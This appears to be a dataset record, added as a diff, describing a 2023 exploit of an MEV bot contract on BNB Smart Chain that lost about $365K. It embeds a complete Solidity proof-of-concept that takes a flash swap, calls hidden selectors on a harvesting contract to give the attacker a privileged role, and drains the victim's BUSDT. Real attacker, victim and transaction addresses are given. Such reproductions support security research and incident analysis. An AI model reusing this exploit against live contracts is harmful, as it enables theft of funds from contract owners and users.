@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20231101_mev0x8c2d",
+  "slug": "mev0x8c2d_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "MEV_0x8c2d",
+  "attack_date": "2023-11-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "MEV_0x8c2d - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~$365K\n// Attacker : https://bscscan.com/address/0x69e068eb917115ed103278b812ec7541f021cea0\n// Attack Contract : https://bscscan.com/address/0x3918e0d26b41134c006e8d2d7e3206a53b006108\n// Victim Contract : https://bscscan.com/address/0x8c2d4ed92badb9b65f278efb8b440f4bc995ffe7\n// Attack Tx : https://explorer.phalcon.xyz/tx/bsc/0x3dcb26a1f49eb4d02ca29960b4833bfb2e83d7b5d9591aed1204168944c8c9b3\n\n// @Analysis\n// https://twitter.com/Phalcon_xyz/status/1723897569661657553\n\ncontract ContractTest is Test {\n    IERC20 private constant BUSDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    Uni_Pair_V2 private constant WBNB_BUSDT = Uni_Pair_V2(0x16b9a82891338f9bA80E2D6970FddA79D1eb0daE);\n    address private constant victimMevBot = 0x8C2D4ed92Badb9b65f278EfB8b440F4BC995fFe7;\n    address private constant assetHarvestingContract = 0x19a23DdAA47396335894229E0439D3D187D89eC9;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 33_435_892);\n        vm.label(address(BUSDT), \"BUSDT\");\n        vm.label(address(WBNB_BUSDT), \"WBNB_BUSDT\");\n        vm.label(victimMevBot, \"victimMevBot\");\n        vm.label(assetHarvestingContract, \"assetHarvestingContract\");\n    }\n\n    function testExploit() public {\n        deal(address(BUSDT), address(this), 0);\n        bytes memory data = abi.encode(assetHarvestingContract, victimMevBot);\n        WBNB_BUSDT.swap(BUSDT.balanceOf(victimMevBot), 0, address(this), data);\n    }\n\n    function pancakeCall(address _sender, uint256 _amount0, uint256 _amount1, bytes calldata _data) external {\n        // (address _assetHarvestingContract, address _victimMevBot) = abi.decode(\n        //     _data,\n        //     (address, address)\n        // );\n        BUSDT.approve(assetHarvestingContract, type(uint256).max);\n        uint256 currentTimePlusOne = block.timestamp + 1;\n        uint256 chainId;\n        assembly {\n            chainId := chainid()\n        }\n        // Start exploit\n        // Use function with 0xac3994ec selector to designate privileged role for attacker in the victim contract\n        designateRole(currentTimePlusOne, chainId);\n        // Transfer BUSDT from victim to attacker\n        harvestAssets(currentTimePlusOne, chainId);\n        // End exploit\n\n        BUSDT.approve(assetHarvestingContract, 0);\n\n        // Repay BUSDT loan\n        uint256 repayAmount = 1 + (3 * _amount0) / 997 + _amount0;\n        BUSDT.transfer(address(WBNB_BUSDT), repayAmount);\n\n        emit log_named_decimal_uint(\n            \"Attacker BUSDT balance after exploit\", BUSDT.balanceOf(address(this)), BUSDT.decimals()\n        );\n    }\n\n    function designateRole(uint256 time, uint256 chain) internal {\n        (bool success,) = assetHarvestingContract.call(\n            abi.encodeWithSelector(\n                bytes4(0xac3994ec),\n                BUSDT.balanceOf(address(this)),\n                uint8(0),\n                (time << 96) | ((chain << 64) & 0xffffffff0000000000000000),\n                uint8(0),\n                address(BUSDT),\n                uint8(0),\n                uint8(0),\n                address(this)\n            )\n        );\n        require(success, \"Call to designateRole() fail\");\n    }\n\n    function harvestAssets(uint256 time, uint256 chain) internal {\n        (bool success,) = assetHarvestingContract.call(\n            abi.encodeWithSelector(\n                bytes4(0x1270d364),\n                BUSDT.balanceOf(address(this)),\n                uint8(0),\n                (time << 96) | ((chain << 64) & 0xffffffff0000000000000000),\n                uint8(0),\n                address(BUSDT),\n                uint8(0),\n                uint8(0),\n                victimMevBot,\n                address(this),\n                uint8(0)\n            )\n        );\n        require(success, \"Call to harvestAssets() fail\");\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-11/MEV_0x8c2d_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/Phalcon_xyz/status/1723897569661657553"
+    ]
+  }
+}
